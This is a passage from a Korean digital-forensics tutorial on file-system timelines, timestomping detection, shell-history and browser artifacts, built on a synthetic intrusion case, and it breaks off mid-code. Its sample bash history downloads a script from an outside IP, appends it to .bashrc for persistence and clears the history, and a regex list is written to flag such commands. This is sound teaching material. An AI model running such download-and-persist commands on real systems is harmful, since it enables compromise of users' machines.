+gone = <span class="p">bytearray</span>(entry(<span class="s">b"SECRET  DOC"</span>, <span class="num">0x20</span>, <span class="num">9</span>, <span class="num">40960</span>, date, time))
+gone[<span class="num">0</span>] = <span class="num">0xE5</span>                                  <span class="c"># 삭제 = 첫 글자를 E5로 바꾸는 것이 전부다</span>
+
+<span class="k">for</span> raw <span class="k">in</span> (live, <span class="p">bytes</span>(gone)):
+    f = struct.unpack(<span class="s">"&lt;11sBBBHHHHHHHI"</span>, raw)
+    state = <span class="s">"삭제됨"</span> <span class="k">if</span> raw[<span class="num">0</span>] == <span class="num">0xE5</span> <span class="k">else</span> <span class="s">"사용 중"</span>
+    name = (<span class="s">"?"</span> <span class="k">if</span> raw[<span class="num">0</span>] == <span class="num">0xE5</span> <span class="k">else</span> <span class="s">""</span>) + f[<span class="num">0</span>].decode(<span class="s">"latin-1"</span>)[(raw[<span class="num">0</span>] == <span class="num">0xE5</span>):]
+    cluster = (f[<span class="num">7</span>] &lt;&lt; <span class="num">16</span>) | f[<span class="num">10</span>]
+    <span class="p">print</span>(<span class="s">f"{state}  이름 {name!r}  시작 클러스터 {cluster}  크기 {f[11]}  수정 {dos_dt(f[9], f[8])}"</span>)
+<span class="p">print</span>(<span class="s">"삭제 항목의 첫 바이트:"</span>, <span class="p">hex</span>(gone[<span class="num">0</span>]), <span class="s">"-&gt; 첫 글자만 잃고 크기·클러스터·시각은 남는다"</span>)</pre>
+<pre class="output" data-run="false">사용 중  이름 'REPORT  TXT'  시작 클러스터 5  크기 1234  수정 2026-03-14 10:20:30
+삭제됨  이름 '?ECRET  DOC'  시작 클러스터 9  크기 40960  수정 2026-03-14 10:20:30
+삭제 항목의 첫 바이트: 0xe5 -&gt; 첫 글자만 잃고 크기·클러스터·시각은 남는다</pre>
+    <p>이름의 첫 글자만 잃고 <b>시작 클러스터(9)와 크기(40960)</b>가 남아 있으니, 그 클러스터가 아직 덮어써지지 않았다면 내용을 읽을 수 있습니다. 파일 이름이 긴 경우에는 앞에 <b>LFN(긴 이름) 항목</b>이 여러 개 붙고 속성이 <code>0x0F</code>인데, 이것도 같이 <code>E5</code>가 됩니다.</p>
+    <div class="note"><b>휴지통·되돌리기도 단서</b>"삭제"는 대개 휴지통으로 이동(이름 변경)입니다. 윈도 <code>$Recycle.Bin</code>의 <code>$I…</code> 파일에는 원래 경로와 삭제 시각이, <code>$R…</code>에는 내용이 들어 있습니다. macOS의 <code>~/.Trash</code>, 리눅스의 <code>~/.local/share/Trash/info/*.trashinfo</code>(원래 경로·삭제 시각)도 같은 역할을 합니다.</div>
+
+    <h3 id="timeline-mactime"><span class="num">4-3</span>mactime 방식 타임라인 만들기</h3>
+    <p>The Sleuth Kit의 <code>fls</code>는 이미지 안 모든 파일의 MACB를 <b>본문 파일(body file)</b>이라는 텍스트로 뽑고, <code>mactime</code>이 이를 시간순 표로 바꿉니다. 실제 이미지에서는 이렇게 씁니다. (이 환경에는 설치되어 있지 않아 실행하지 않고 명령만 보여 줍니다.)</p>
+<pre class="code" data-run="false">$ fls -r -m / image.dd &gt; body.txt           <span class="c"># 파일 시스템 전체의 MACB를 본문 파일로</span>
+$ mactime -b body.txt -z Asia/Seoul 2026-03-14..2026-03-15 &gt; timeline.txt
+$ mactime -b body.txt -d -z UTC &gt; timeline.csv      <span class="c"># 스프레드시트용 CSV</span>
+$ log2timeline.py plaso.dump image.dd              <span class="c"># 로그·레지스트리·브라우저까지 합치는 Plaso</span></pre>
+    <p>도구가 만드는 형식을 이해하려고, 합성 침해 사고의 본문 파일을 직접 읽어 같은 모양의 표로 바꿔 봅니다. 사건은 <b>"메일로 받은 압축 파일을 열자 스크립트가 /tmp에 생기고 로그인 설정이 바뀌었다"</b>입니다. 본문 파일의 시각은 유닉스 초이고, 출력은 KST로 바꿨습니다. 한 줄의 4글자 <code>macb</code>는 해당 시각에 어떤 시각이 일치했는지(없으면 <code>.</code>)입니다.</p>
+<pre class="code"><span class="k">from</span> datetime <span class="k">import</span> datetime, timedelta, timezone
+
+KST = timezone(timedelta(hours=<span class="num">9</span>))
+T = <span class="k">lambda</span> s: <span class="p">int</span>(datetime.strptime(<span class="s">"2026-03-14 "</span> + s, <span class="s">"%Y-%m-%d %H:%M:%S"</span>).replace(tzinfo=KST).timestamp())
+OLD = <span class="p">int</span>(datetime(<span class="num">2026</span>, <span class="num">3</span>, <span class="num">10</span>, <span class="num">14</span>, <span class="num">0</span>, <span class="num">0</span>, tzinfo=KST).timestamp())
+
+<span class="c"># Sleuth Kit 본문 파일(body file) 형식: MD5|이름|inode|모드|UID|GID|크기|atime|mtime|ctime|crtime</span>
+BODY = <span class="s">f"""\
+0|/home/minjun/Downloads/invoice_0314.zip|1201|r/rrw-r--r--|1000|1000|48210|{T('10:21:05')}|{T('10:20:41')}|{T('10:20:41')}|{T('10:20:41')}
+0|/tmp/.cache/updater.sh|3310|r/rrwxr-xr-x|1000|1000|612|{T('10:21:09')}|{T('10:21:09')}|{T('10:21:11')}|{T('10:21:09')}
+0|/home/minjun/.bashrc|1101|r/rrw-r--r--|1000|1000|3920|{T('10:21:09')}|{T('10:21:12')}|{T('10:21:12')}|{OLD - 86400 * 90}
+0|/var/log/auth.log|900|r/rrw-r-----|0|4|88210|{T('10:21:30')}|{T('10:21:30')}|{T('10:21:30')}|{OLD - 86400 * 200}
+0|/home/minjun/Documents/budget.xlsx|1410|r/rrw-r--r--|1000|1000|20480|{T('10:35:50')}|{OLD}|{OLD}|{OLD - 86400 * 30}
+"""</span>
+
+events = {}                                           <span class="c"># (시각, 파일) -&gt; 어떤 시간 종류인가</span>
+meta = {}
+<span class="k">for</span> line <span class="k">in</span> BODY.strip().splitlines():
+    _, name, inode, mode, _, _, size, a, m, c, b = line.split(<span class="s">"|"</span>)
+    meta[name] = (<span class="p">int</span>(size), mode, inode)
+    <span class="k">for</span> letter, ts <span class="k">in</span> <span class="p">zip</span>(<span class="s">"macb"</span>, (m, a, c, b)):
+        events.setdefault((<span class="p">int</span>(ts), name), <span class="p">set</span>()).add(letter)
+
+<span class="p">print</span>(<span class="s">"Date                       Size Type Mode          Meta File Name"</span>)
+last = <span class="k">None</span>
+<span class="k">for</span> (ts, name), kinds <span class="k">in</span> <span class="p">sorted</span>(events.items()):
+    <span class="k">if</span> ts &lt; T(<span class="s">"10:00:00"</span>):
+        <span class="k">continue</span>                                      <span class="c"># 이번 사건 시간대 밖(아주 오래된 시각)은 접는다</span>
+    stamp = datetime.fromtimestamp(ts, KST).strftime(<span class="s">"%a %b %d %Y %H:%M:%S"</span>)
+    flags = <span class="s">""</span>.join(k <span class="k">if</span> k <span class="k">in</span> kinds <span class="k">else</span> <span class="s">"."</span> <span class="k">for</span> k <span class="k">in</span> <span class="s">"macb"</span>)
+    size, mode, inode = meta[name]
+    <span class="p">print</span>(<span class="s">f"{stamp if stamp != last else ' ' * len(stamp)} {size:7d} {flags} {mode:12s} {inode:&gt;6s} {name}"</span>)
+    last = stamp</pre>
+<pre class="output" data-run="false">Date                       Size Type Mode          Meta File Name
+Sat Mar 14 2026 10:20:41   48210 m.cb r/rrw-r--r--   1201 /home/minjun/Downloads/invoice_0314.zip
+Sat Mar 14 2026 10:21:05   48210 .a.. r/rrw-r--r--   1201 /home/minjun/Downloads/invoice_0314.zip
+Sat Mar 14 2026 10:21:09    3920 .a.. r/rrw-r--r--   1101 /home/minjun/.bashrc
+                             612 ma.b r/rrwxr-xr-x   3310 /tmp/.cache/updater.sh
+Sat Mar 14 2026 10:21:11     612 ..c. r/rrwxr-xr-x   3310 /tmp/.cache/updater.sh
+Sat Mar 14 2026 10:21:12    3920 m.c. r/rrw-r--r--   1101 /home/minjun/.bashrc
+Sat Mar 14 2026 10:21:30   88210 mac. r/rrw-r-----    900 /var/log/auth.log
+Sat Mar 14 2026 10:35:50   20480 .a.. r/rrw-r--r--   1410 /home/minjun/Documents/budget.xlsx</pre>
+    <p>읽는 순서는 다음과 같습니다.</p>
+    <ol>
+      <li><b>10:20:41 <code>m.cb</code></b> 압축 파일이 받아졌습니다(내용 기록 M, 생성 B).</li>
+      <li><b>10:21:05 <code>.a..</code></b> 누군가 그 파일을 읽었습니다(풀기 또는 열기).</li>
+      <li><b>10:21:09 <code>ma.b</code></b> <code>/tmp/.cache/updater.sh</code>가 막 만들어졌습니다. 같은 초에 <code>.bashrc</code>가 읽혔습니다.</li>
+      <li><b>10:21:11 <code>..c.</code></b> 같은 스크립트에 C만 갱신됩니다. 내용은 그대로인데 inode가 바뀐 것이므로 <code>chmod +x</code> 같은 권한 변경의 전형적인 모양입니다.</li>
+      <li><b>10:21:12 <code>m.c.</code></b> <code>.bashrc</code>의 내용이 바뀌었습니다. 로그인할 때 스크립트가 실행되도록 고친 지속성(persistence) 설정으로 의심됩니다.</li>
+      <li><b>10:21:30</b> 인증 로그가 갱신되었습니다(권한 관련 동작 가능성).</li>
+      <li><b>10:35:50 <code>.a..</code></b> 14분 뒤 예산 파일이 읽혔습니다. 수정 시각은 3월 10일로 옛날 그대로입니다.</li>
+    </ol>
+    <p>이렇게 "접근만" 있는 줄과 "생성+수정" 있는 줄을 구분하면 공격자의 <b>행동 순서</b>가 보입니다. 본문 파일의 한계도 있습니다. 시각은 파일 시스템 장부에 적힌 값일 뿐 "누가 했는가"는 알려 주지 않으므로, 이 줄들은 인증 로그·셸 히스토리(5장)·네트워크 기록(7장)과 겹쳐 봐야 가설이 됩니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>타임라인 습관</th><th>이유</th></tr>
+      <tr><td>시간대를 맨 위에 적는다(UTC/KST)</td><td>NTFS·ext4는 UTC, FAT는 로컬이라 섞이면 9시간이 어긋남</td></tr>
+      <tr><td>사건 시각 앞뒤 5~10분을 먼저 본다</td><td>전체가 아니라 의심 구간부터 읽어야 몇만 줄에서 길을 잃지 않음</td></tr>
+      <tr><td><code>m.c.</code>/<code>macb</code>/<code>.a..</code>를 구분해 읽는다</td><td>생성·수정·읽기가 서로 다른 행동</td></tr>
+      <tr><td>로그·히스토리와 한 표에 합친다</td><td>파일 시각 하나만으로는 행위자를 모름</td></tr>
+    </table></div>
+
+    <h3 id="timeline-stomp"><span class="num">4-4</span>타임스톰핑 의심하기</h3>
+    <p><b>타임스톰핑(timestomping)</b>은 공격자가 파일의 시각을 정상 파일처럼 보이게 고치는 행위입니다. 대부분의 방법은 NTFS의 <code>$STANDARD_INFORMATION</code>(SI) 시각만 바꿉니다. SI는 프로그램이 API로 쓸 수 있는 시각이고, 탐색기와 대부분의 도구가 이 값을 보여 줍니다. 반면 <code>$FILE_NAME</code>(FN)의 시각은 커널이 갱신해서 일반 API로는 바꾸기 어렵습니다. 그래서 둘을 비교합니다.</p>
+<pre class="code"><span class="k">from</span> datetime <span class="k">import</span> datetime, timedelta
+
+EPOCH = datetime(<span class="num">1601</span>, <span class="num">1</span>, <span class="num">1</span>)               <span class="c"># NTFS FILETIME: 1601-01-01 UTC부터 100나노초 단위</span>
+
+
+<span class="k">def</span> ft(n):
+    <span class="k">return</span> EPOCH + timedelta(microseconds=n // <span class="num">10</span>)
+
+
+<span class="k">def</span> to_ft(dt):
+    <span class="k">return</span> <span class="p">int</span>((dt - EPOCH).total_seconds()) * <span class="num">10_000_000</span> + dt.microsecond * <span class="num">10</span>
+
+
+<span class="c"># 합성 MFT 기록: $STANDARD_INFORMATION(SI)과 $FILE_NAME(FN)의 생성 시각</span>
+records = [
+    (<span class="s">"normal.docx"</span>, to_ft(datetime(<span class="num">2026</span>, <span class="num">3</span>, <span class="num">10</span>, <span class="num">1</span>, <span class="num">0</span>, <span class="num">0</span>, <span class="num">481_233</span>)), to_ft(datetime(<span class="num">2026</span>, <span class="num">3</span>, <span class="num">10</span>, <span class="num">1</span>, <span class="num">0</span>, <span class="num">0</span>, <span class="num">481_233</span>))),
+    (<span class="s">"tool.exe"</span>,    to_ft(datetime(<span class="num">2019</span>, <span class="num">5</span>, <span class="num">20</span>, <span class="num">8</span>, <span class="num">0</span>, <span class="num">0</span>)),          to_ft(datetime(<span class="num">2026</span>, <span class="num">3</span>, <span class="num">14</span>, <span class="num">1</span>, <span class="num">21</span>, <span class="num">9</span>, <span class="num">112_908</span>))),
+    (<span class="s">"unzipped.txt"</span>, to_ft(datetime(<span class="num">2026</span>, <span class="num">3</span>, <span class="num">12</span>, <span class="num">9</span>, <span class="num">30</span>, <span class="num">0</span>, <span class="num">903_511</span>)), to_ft(datetime(<span class="num">2026</span>, <span class="num">3</span>, <span class="num">14</span>, <span class="num">1</span>, <span class="num">22</span>, <span class="num">40</span>, <span class="num">77_201</span>))),
+]
+<span class="k">for</span> name, si, fn <span class="k">in</span> records:
+    notes = []
+    <span class="k">if</span> si &lt; fn:                                            <span class="c"># 압축 해제·이동도 같은 모양을 만든다(거짓 양성)</span>
+        notes.append(<span class="s">"SI 생성 &lt; FN 생성"</span>)                       <span class="c"># 가장 흔한 타임스톰핑 단서</span>
+    <span class="k">if</span> si % <span class="num">10_000_000</span> == <span class="num">0</span>:
+        notes.append(<span class="s">"SI 소수점 이하 0"</span>)                        <span class="c"># 도구가 초 단위로 맞춘 흔적</span>
+    <span class="p">print</span>(<span class="s">f"{name:12s} SI {ft(si)}Z  FN {ft(fn)}Z  -&gt;"</span>, <span class="s">", "</span>.join(notes) <span class="k">or</span> <span class="s">"특이점 없음"</span>)
+<span class="p">print</span>(<span class="s">"FILETIME 예:"</span>, to_ft(datetime(<span class="num">2026</span>, <span class="num">3</span>, <span class="num">14</span>, <span class="num">1</span>, <span class="num">20</span>)), <span class="s">"-&gt; Unix 초"</span>, to_ft(datetime(<span class="num">2026</span>, <span class="num">3</span>, <span class="num">14</span>, <span class="num">1</span>, <span class="num">20</span>)) // <span class="num">10</span>**<span class="num">7</span> - <span class="num">11644473600</span>)</pre>
+<pre class="output" data-run="false">normal.docx  SI 2026-03-10 01:00:00.481233Z  FN 2026-03-10 01:00:00.481233Z  -&gt; 특이점 없음
+tool.exe     SI 2019-05-20 08:00:00Z  FN 2026-03-14 01:21:09.112908Z  -&gt; SI 생성 &lt; FN 생성, SI 소수점 이하 0
+unzipped.txt SI 2026-03-12 09:30:00.903511Z  FN 2026-03-14 01:22:40.077201Z  -&gt; SI 생성 &lt; FN 생성
+FILETIME 예: 134179248000000000 -&gt; Unix 초 1773451200</pre>
+    <p>이 표에서 <code>tool.exe</code>는 SI 생성이 2019년인데 FN 생성(실제로 MFT에 올라온 때)은 2026년 3월 14일 01:21 UTC입니다. 게다가 SI의 소수점 이하가 <b>정확히 0</b>입니다. 정상적으로 만들어진 파일은 100나노초 단위가 우연히 모두 0일 확률이 극히 낮은데, 시각을 지정해 넣는 도구는 초 단위로 맞추는 경우가 많습니다. 마지막 줄은 FILETIME 정수를 유닉스 초로 바꾸는 법입니다.</p>
+    <div class="warn"><b>"의심"이지 "증명"이 아닙니다</b>SI 생성 시각이 FN보다 이른 경우는 압축 해제 도구가 시각을 보존할 때, 다른 볼륨에서 이동할 때도 생깁니다(위 <code>unzipped.txt</code>가 그 예). 소수점 이하가 0인 시각도 FAT에서 복사한 파일에서는 정상입니다. 반드시 <code>$UsnJrnl</code> 기록, 이벤트 로그, 프로그램 실행 흔적과 맞춰 봅니다. 실무에서는 MFT를 <code>MFTECmd</code>, <code>analyzeMFT</code> 같은 도구로 파싱합니다.</div>
+    <p><b>자주 하는 실수</b></p>
+    <ul>
+      <li>C(ctime)를 "생성 시각"이라고 읽는다 → 유닉스의 C는 메타데이터가 바뀐 시각입니다. 생성은 B입니다.</li>
+      <li>파일을 복사하거나 압축 해제한 뒤 그 시각을 증거로 쓴다 → 복사본의 B/C는 작업한 때입니다. <b>원본 이미지</b>의 시각을 읽으세요.</li>
+      <li>FAT와 NTFS의 시각을 같은 기준으로 합친다 → FAT는 로컬 시각이고 2초 단위입니다.</li>
+      <li>atime 하나로 "열어 봤다"를 결론 낸다 → 마운트 옵션과 백신·인덱서가 읽기에 포함됩니다.</li>
+    </ul>
+    <p><a href="/study/ctf?category=FORENSICS">관련 CTF 포렌식 문제에서 가상 자료 분석하기</a></p>
+
+    <div class="quiz">
+      <h4>✅ 확인 문제</h4>
+      <details><summary>Q1. 유닉스 계열 <code>stat</code>의 <code>Change</code>(ctime)는 파일이 만들어진 시각인가요?</summary><span class="ans">아니오. inode(메타데이터)가 마지막으로 바뀐 시각이다</span> — 만든 시각은 birth(crtime)입니다. 그리고 <code>touch</code>로도 ctime은 마음대로 되돌릴 수 없습니다.</details>
+      <details><summary>Q2. 수정 시각(mtime)은 2020년인데 ctime이 어제인 파일이 있습니다. 어떤 가능성을 떠올리나요?</summary><span class="ans">시각을 되돌렸거나 어제 파일이 옮겨지거나 권한이 바뀐 것</span> — 단정은 금물이고, 같은 시각대의 로그와 함께 확인합니다.</details>
+      <details><summary>Q3. FAT 디렉터리 항목의 첫 바이트가 <code>E5</code>입니다. 무슨 뜻이고 무엇이 남나요?</summary><span class="ans">삭제된 항목이며 첫 글자 외의 이름, 시작 클러스터, 크기, 시각이 남는다</span> — 해당 클러스터가 덮어써지기 전이면 내용도 읽을 수 있습니다.</details>
+      <details><summary>Q4. NTFS FILETIME 정수 <code>134179248000000000</code>은 몇 시일까요?</summary><span class="ans">2026-03-14 01:20:00 UTC (KST 10:20)</span> — 1601-01-01부터 100나노초 단위이므로 1천만으로 나누고 11644473600초를 빼면 유닉스 시각 1773451200입니다.</details>
+    </div>
+    <div class="tip"><b>🧩 4장 미니 과제</b>① 본인 PC의 연습용 폴더에 파일 몇 개를 만들고 <code>stat</code>으로 M·A·C·B를 기록한 뒤, 파일 하나를 <code>touch -t</code>로 과거로 돌려 ctime만 변하지 않는 것을 확인하세요. ② 위 <code>BODY</code>에 한 줄을 추가해(예: 10:22:00에 <code>~/.ssh/authorized_keys</code> 수정) 사건 흐름을 한 줄 더 해석해 보세요. ③ <a href="/study/ctf?category=FORENSICS">FORENSICS 분야의 CTF 문제</a>에서 시각 정보가 나오는 문제를 하나 골라 UTC와 KST 두 가지 시각으로 타임라인을 적습니다.</div>
+    <label class="done-check"><input type="checkbox" data-done="timeline"> 4장 완료</label>
+  </section>
+  <section class="part" id="artifacts" data-part="artifacts">
+    <h2>5. OS와 브라우저 아티팩트</h2>
+    <p class="lead">운영체제와 프로그램은 일하면서 흔적을 남깁니다. <b>아티팩트(artifact)</b>는 사용자가 지우려고 하지 않은, 동작의 부산물입니다. 그래서 거짓말을 덜 하는 단서가 됩니다.</p>
+    <p>명령 기록, 방문한 주소, 최근에 연 문서, 실행한 프로그램 목록 같은 것이 아티팩트입니다. 이 장에서는 한 사건의 같은 순간(2026-03-14 10:20 KST 전후)이 여러 곳에 어떻게 다른 모양으로 남는지, 그리고 <b>서로 다른 시계(epoch)</b>를 하나의 시간으로 맞추는 법을 배웁니다. 모든 자료는 합성이며, 윈도·macOS 쪽은 구조와 위치 중심으로 설명합니다.</p>
+
+    <h3 id="artifacts-shell"><span class="num">5-1</span>셸 히스토리</h3>
+    <p>터미널에서 친 명령은 파일로 남는 경우가 많습니다. 어떤 도구를 내려받았고, 어디에 접속했고, 무엇을 숨기려 했는지가 가장 직접적으로 드러나는 아티팩트입니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>셸</th><th>파일</th><th>시각 저장</th><th>저장 시점</th></tr>
+      <tr><td>bash</td><td><code>~/.bash_history</code></td><td><code>HISTTIMEFORMAT</code>를 설정했을 때만 <code>#유닉스초</code> 줄로</td><td>기본은 <b>셸이 종료될 때</b> 한꺼번에(<code>history -a</code>로 즉시 저장 가능)</td></tr>
+      <tr><td>zsh</td><td><code>~/.zsh_history</code></td><td><code>EXTENDED_HISTORY</code> 설정 시 <code>: 초:걸린초;명령</code></td><td><code>INC_APPEND_HISTORY</code> 설정 시 즉시</td></tr>
+      <tr><td>fish</td><td><code>~/.local/share/fish/fish_history</code></td><td>항상 <code>when:</code> 항목에 포함</td><td>명령 실행 직후</td></tr>
+      <tr><td>PowerShell</td><td><code>%APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt</code></td><td>없음(순서만)</td><td>입력 직후</td></tr>
+    </table></div>
+    <p>합성 사건의 bash와 zsh 기록을 합쳐 시간순으로 나열하고, 의심되는 패턴에 표시를 붙이는 코드입니다. 4장 타임라인의 같은 시각(10:21:09에 <code>/tmp/.cache/updater.sh</code> 생성, 10:21:12에 <code>.bashrc</code> 수정)과 맞아떨어지는지 확인해 보세요.</p>
+<pre class="code"><span class="k">import</span> re
+<span class="k">from</span> datetime <span class="k">import</span> datetime, timedelta, timezone
+
+KST = timezone(timedelta(hours=<span class="num">9</span>))
+<span class="c"># bash: HISTTIMEFORMAT를 설정하면 각 명령 위에 "#유닉스초" 줄이 함께 저장된다</span>
+BASH = <span class="s">"""\
+#1773451265
+unzip ~/Downloads/invoice_0314.zip -d /tmp/.cache
+#1773451269
+curl -s http://203.0.113.50/u.sh -o /tmp/.cache/updater.sh
+#1773451271
+chmod +x /tmp/.cache/updater.sh
+#1773451272
+echo 'bash /tmp/.cache/updater.sh &amp;' &gt;&gt; ~/.bashrc
+#1773451340
+history -c
+"""</span>
+<span class="c"># zsh: EXTENDED_HISTORY 형식은 ": 유닉스초:걸린초;명령"</span>
+ZSH = <span class="s">"""\
+: 1773451270:0;cd /tmp
+: 1773451275:2;python3 -c 'import base64;print(base64.b64decode("aGVsbG8="))'
+: 1773451300:0;ssh admin@198.51.100.20
+"""</span>
+SUSPICIOUS = [
+    (<span class="s">r"curl|wget"</span>, <span class="s">"외부에서 내려받기"</span>),
+    (<span class="s">r"unzip|tar -x"</span>, <span class="s">"압축 풀기"</span>),
+    (<span class="s">r"chmod \+x"</span>, <span class="s">"실행 권한 부여"</span>),
+    (<span class="s">r"&gt;&gt;\s*~?/?\.?(bashrc|profile|zshrc)"</span>, <span class="s">"로그인 시 자동 실행 설정(지속성)"</span>),
+    (<span class="s">r"base64"</span>, <span class="s">"인코딩/디코딩"</span>),
+    (<span class="s">r"history -c|rm .*history"</span>, <span class="s">"기록 지우기 시도"</span>),
+    (<span class="s">r"\bssh\b|\bscp\b"</span>, <span class="s">"원격 접속"</span>),
+]
+
+
+<span class="k">def</span> parse_bash(text):
+    ts = <span class="k">None</span>
+    <span class="k">for</span> line <span class="k">in</span> text.splitlines():
+        <span class="k">if</span> re.fullmatch(<span class="s">r"#\d{9,10}"</span>, line):
+            ts = <span class="p">int</span>(line[<span class="num">1</span>:])
+        <span class="k">else</span>:
+            <span class="k">yield</span> ts, line
+
+
+<span class="k">def</span> parse_zsh(text):
+    <span class="k">for</span> line <span class="k">in</span> text.splitlines():
+        m = re.match(<span class="s">r"^: (\d+):(\d+);(.*)$"</span>, line)
+        <span class="k">if</span> m:
+            <span class="k">yield</span> <span class="p">int</span>(m.group(<span class="num">1</span>)), m.group(<span class="num">3</span>)
+
+
+rows = <span class="p">sorted</span>(<span class="p">list</span>(parse_bash(BASH)) + <span class="p">list</span>(parse_zsh(ZSH)))
+<span class="k">for</span> ts, cmd <span class="k">in</span> rows:
+    when = datetime.fromtimestamp(ts, KST).strftime(<span class="s">"%H:%M:%S"</span>)
+    tags = [label <span class="k">for</span> pat, label <span class="k">in</span> SUSPICIOUS <span class="k">if</span> re.search(pat, cmd)]
+    <span class="p">print</span>(<span class="s">f"{when} {cmd[:58]:58s} {', '.join(tags)}"</span>)</pre>
+<pre class="output" data-run="false">10:21:05 unzip ~/Downloads/invoice_0314.zip -d /tmp/.cache          압축 풀기
+10:21:09 curl -s http://203.0.113.50/u.sh -o /tmp/.cache/updater.sh 외부에서 내려받기
+10:21:10 cd /tmp                                                    
+10:21:11 chmod +x /tmp/.cache/updater.sh                            실행 권한 부여
+10:21:12 echo 'bash /tmp/.cache/updater.sh &amp;' &gt;&gt; ~/.bashrc          로그인 시 자동 실행 설정(지속성)
+10:21:15 python3 -c 'import base64;print(base64.b64decode("aGVsbG8= 인코딩/디코딩
+10:21:40 ssh admin@198.51.100.20                                    원격 접속
+10:22:20 history -c                                                 기록 지우기 시도</pre>
+    <p>파일시스템 타임라인은 "무엇이 바뀌었나"를, 히스토리는 "무슨 명령이 있었나"를 알려 주므로 둘을 합치면 <b>행위자의 의도</b>가 한 줄로 이어집니다. 마지막 <code>history -c</code>는 메모리의 명령 목록을 비우는 명령입니다. bash는 보통 종료할 때 목록을 파일에 쓰기 때문에, 이 세션의 명령은 파일에 남지 않고 <code>histappend</code>가 꺼져 있으면 이전 기록까지 빈 목록으로 덮어써질 수 있습니다. 그래서 파일 시각(<code>.bash_history</code>의 mtime), 디스크 조각, 다른 셸의 기록을 함께 봅니다.</p>
+    <div class="warn"><b>히스토리가 비어 있다는 말은 "명령이 없었다"가 아닙니다</b><code>HISTFILE=/dev/null</code>, <code>unset HISTFILE</code>, 앞에 공백을 붙인 명령(<code>HISTCONTROL=ignorespace</code>일 때 저장 안 됨), 비대화형 셸(스크립트·cron·ssh 원격 실행)은 기록되지 않습니다. 또 <code>HISTSIZE</code>를 넘으면 오래된 줄부터 잘립니다. "기록이 없음"은 별도의 단서이지 결론이 아닙니다.</div>
+
+    <h3 id="artifacts-browser"><span class="num">5-2</span>브라우저 방문 기록과 시간 변환</h3>
+    <p>브라우저는 방문 기록, 다운로드, 검색어, 자동완성을 대부분 <b>SQLite 파일</b>로 저장합니다. Chrome 계열은 프로필 폴더의 <code>History</code>(확장자 없음)이고, Firefox는 <code>places.sqlite</code>, Safari는 <code>History.db</code>입니다. 브라우저가 켜져 있으면 파일이 잠기므로 <b>사본</b>(<code>-wal</code> 파일 포함)을 만들어 읽기 전용으로 엽니다. 아래 <code>History</code>는 Chrome의 <code>urls</code> 표를 단순화한 합성 DB입니다.</p>
+<pre class="code" data-run="false">$ sqlite3 -readonly -header -column History "SELECT id, last_visit_time, datetime(last_visit_time/1000000-11644473600, 'unixepoch', 'localtime') AS kst, visit_count AS n, url FROM urls ORDER BY last_visit_time;"
+$ sqlite3 -readonly History ".schema urls"</pre>
+<pre class="output" data-run="false">id  last_visit_time    kst                  n  url                                 
+--  -----------------  -------------------  -  ------------------------------------
+1   13417924800000000  2026-03-14 10:20:00  3  https://club.example.com/login      
+2   13417924895000000  2026-03-14 10:21:35  2  https://club.example.com/notices/12 
+3   13417925210000000  2026-03-14 10:26:50  1  https://files.example.net/share/9f3a
+4   13417925500000000  2026-03-14 10:31:40  8  https://mail.example.org/inbox      
+CREATE TABLE urls(id INTEGER PRIMARY KEY, url LONGVARCHAR, title LONGVARCHAR, visit_count INTEGER DEFAULT 0 NOT NULL, typed_count INTEGER DEFAULT 0 NOT NULL, last_visit_time INTEGER NOT NULL, hidden INTEGER DEFAULT 0 NOT NULL);</pre>
+    <p><code>last_visit_time</code>의 <code>13417924800000000</code>은 이상한 숫자처럼 보이지만, <b>WebKit 시간</b>입니다. 1601-01-01 00:00 UTC부터 <b>마이크로초</b> 단위로 센 값이라 유닉스 시각 1970년과 <code>11644473600</code>초 차이가 납니다. 쿼리의 <code>/1000000-11644473600</code>이 이 보정이고, <code>'localtime'</code>이 시간대(KST) 변환입니다. 브라우저·운영체제마다 쓰는 시계가 다르므로 한자리에 모아 둡니다.</p>
+<pre class="code"><span class="k">from</span> datetime <span class="k">import</span> datetime, timedelta, timezone
+
+UTC = timezone.utc
+KST = timezone(timedelta(hours=<span class="num">9</span>))
+moment = datetime(<span class="num">2026</span>, <span class="num">3</span>, <span class="num">14</span>, <span class="num">1</span>, <span class="num">20</span>, <span class="num">0</span>, tzinfo=UTC)                 <span class="c"># 같은 순간을 서로 다른 시계로 적는다</span>
+unix = <span class="p">int</span>(moment.timestamp())
+
+<span class="c"># 이름: (기준 시각, 단위(1초 = 몇 개), 쓰는 곳)</span>
+CLOCKS = {
+    <span class="s">"Unix 초"</span>:            (datetime(<span class="num">1970</span>, <span class="num">1</span>, <span class="num">1</span>, tzinfo=UTC), <span class="num">1</span>,           <span class="s">"리눅스·macOS 파일 시각, 로그"</span>),
+    <span class="s">"Unix 밀리초"</span>:        (datetime(<span class="num">1970</span>, <span class="num">1</span>, <span class="num">1</span>, tzinfo=UTC), <span class="num">1_000</span>,       <span class="s">"JavaScript Date.now(), 안드로이드"</span>),
+    <span class="s">"Firefox PRTime(µs)"</span>: (datetime(<span class="num">1970</span>, <span class="num">1</span>, <span class="num">1</span>, tzinfo=UTC), <span class="num">1_000_000</span>,   <span class="s">"Firefox places.sqlite"</span>),
+    <span class="s">"WebKit(µs)"</span>:         (datetime(<span class="num">1601</span>, <span class="num">1</span>, <span class="num">1</span>, tzinfo=UTC), <span class="num">1_000_000</span>,   <span class="s">"Chrome·Edge History, 쿠키"</span>),
+    <span class="s">"Cocoa(초)"</span>:          (datetime(<span class="num">2001</span>, <span class="num">1</span>, <span class="num">1</span>, tzinfo=UTC), <span class="num">1</span>,           <span class="s">"Safari, macOS plist, iOS DB"</span>),
+    <span class="s">"FILETIME(100ns)"</span>:    (datetime(<span class="num">1601</span>, <span class="num">1</span>, <span class="num">1</span>, tzinfo=UTC), <span class="num">10_000_000</span>,  <span class="s">"NTFS, 레지스트리, 윈도 로그"</span>),
+}
+values = {}
+<span class="k">for</span> name, (base, unit, where) <span class="k">in</span> CLOCKS.items():
+    values[name] = <span class="p">int</span>((moment - base).total_seconds() * unit)
+    <span class="p">print</span>(<span class="s">f"{name:18s} {values[name]:&gt;19,d}   {where}"</span>)
+
+
+<span class="k">def</span> decode(n, name):
+    base, unit, _ = CLOCKS[name]
+    <span class="k">return</span> (base + timedelta(seconds=n / unit)).astimezone(KST).strftime(<span class="s">"%Y-%m-%d %H:%M:%S KST"</span>)
+
+
+<span class="k">def</span> guess(n):
